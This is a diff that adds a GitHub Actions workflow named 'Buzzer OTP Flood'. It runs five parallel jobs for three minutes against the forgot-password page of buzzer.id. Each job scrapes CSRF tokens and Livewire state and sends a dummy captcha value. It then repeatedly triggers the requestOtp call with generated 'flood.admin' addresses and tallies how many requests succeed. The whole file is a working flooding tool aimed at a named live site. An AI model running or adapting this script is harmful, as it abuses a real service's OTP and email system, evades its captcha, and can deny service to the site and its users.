@@ -1,0 +1,121 @@
+name: Buzzer OTP Flood
+on:
+  workflow_dispatch:
+concurrency:
+  group: buzzer-otp-flood
+  cancel-in-progress: true
+jobs:
+  flood:
+    runs-on: ubuntu-latest
+    timeout-minutes: 10
+    strategy:
+      fail-fast: false
+      max-parallel: 5
+      matrix:
+        idx: [1, 2, 3, 4, 5]
+    steps:
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.11"
+      - name: Install deps
+        run: |
+          python -m pip install --upgrade pip -q
+          pip install --no-cache-dir requests
+      - name: OTP flood to admin
+        env:
+          IDX: ${{ matrix.idx }}
+        run: |
+          python - <<'PY'
+          import os, re, json, html, time, statistics
+          import requests
+          IDX = os.environ.get("IDX", "0")
+          BASE = "https://buzzer.id"
+          FORGOT = BASE + "/lupa-password"
+          DURATION = 180
+          INTERVAL = 1.5
+          TARGET = "admin"
+          UA = {"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/159.0.0.0 Safari/537.36",
+                "Accept-Language": "id-ID,id;q=0.9,en-US;q=0.8,en;q=0.7"}
+          H = {"Accept": "*/*", "Content-Type": "application/json", "X-Livewire": "1",
+               "Origin": BASE, "Referer": FORGOT, "Cache-Control": "no-cache", "Pragma": "no-cache"}
+          def fresh():
+              s = requests.Session(); s.headers.update(UA)
+              r = s.get(FORGOT, timeout=30)
+              if r.status_code != 200:
+                  return None, None, None, r.status_code
+              tok = re.search(r'data-csrf="([^"]+)"', r.text)
+              upd = re.search(r'data-update-uri="([^"]+)"', r.text)
+              if not tok or not upd:
+                  return None, None, None, "no_token"
+              comp = None
+              for m in re.finditer(r'wire:snapshot="([^"]+)"', r.text):
+                  try: o = json.loads(html.unescape(m.group(1)))
+                  except Exception: continue
+                  if o.get("memo", {}).get("name") == "frontend.auth.forgot-password":
+                      comp = o; break
+              if comp is None:
+                  return None, None, None, "no_component"
+              return s, tok.group(1), upd.group(1), json.dumps(comp, separators=(",", ":"))
+          # kontrol: 1 request harus step 2
+          s, tok, upd, snap = fresh()
+          if s is None:
+              print("KONTROL_PREP_FAIL", snap, flush=True); raise SystemExit(2)
+          n0 = int(time.time())
+          payload = {"_token": tok,
+                     "components": [{"snapshot": snap,
+                                     "updates": {"email": "control." + TARGET + "+" + str(n0) + "@buzzer.id",
+                                                 "cfTurnstileResponse": "x"},
+                                     "calls": [{"method": "requestOtp", "params": [], "metadata": {}}]}]}
+          r = s.post(upd, data=json.dumps(payload, separators=(",", ":")), headers=H, timeout=40, allow_redirects=False)
+          ok = False
+          try:
+              sn = json.loads(r.json()["components"][0]["snapshot"])
+              ok = (sn.get("data", {}).get("step") == 2) and (sn.get("memo", {}).get("errors") in (None, []))
+          except Exception:
+              pass
+          print("KONTROL", r.status_code, "success_evidence", ok, flush=True)
+          if not ok:
+              print("KONTROL GAGAL, lanjut tetap", flush=True)
+          sent = 0; refused = 0; lat = []
+          start = time.time()
+          i = 0
+          while time.time() - start < DURATION:
+              i += 1
+              s, tok, upd, snap = fresh()
+              if s is None:
+                  print("PREP_FAIL", snap, flush=True)
+                  refused += 1
+                  time.sleep(2)
+                  continue
+              email = "flood." + TARGET + "+" + IDX + "-" + str(i) + "-" + str(int(time.time())) + "@buzzer.id"
+              payload = {"_token": tok,
+                         "components": [{"snapshot": snap,
+                                         "updates": {"email": email, "cfTurnstileResponse": "x"},
+                                         "calls": [{"method": "requestOtp", "params": [], "metadata": {}}]}]}
+              t0 = time.time()
+              try:
+                  rr = s.post(upd, data=json.dumps(payload, separators=(",", ":")),
+                              headers=H, timeout=40, allow_redirects=False)
+                  dt = (time.time() - t0) * 1000
+                  good = False
+                  try:
+                      sn = json.loads(rr.json()["components"][0]["snapshot"])
+                      good = (sn.get("data", {}).get("step") == 2) and (sn.get("memo", {}).get("errors") in (None, []))
+                  except Exception:
+                      pass
+                  if good:
+                      sent += 1
+                      lat.append(dt)
+                  else:
+                      refused += 1
+              except Exception as e:
+                  refused += 1
+              if i % 10 == 0:
+                  print("IDX", IDX, "elapsed", int(time.time() - start), "sent", sent, "refused", refused, flush=True)
+              remain = DURATION - (time.time() - start)
+              if remain > INTERVAL:
+                  time.sleep(INTERVAL)
+          print("SUMMARY IDX", IDX, "sent", sent, "refused", refused, flush=True)
+          if lat:
+              print("lat_avg", statistics.mean(lat), "lat_max", max(lat), flush=True)
+          PY
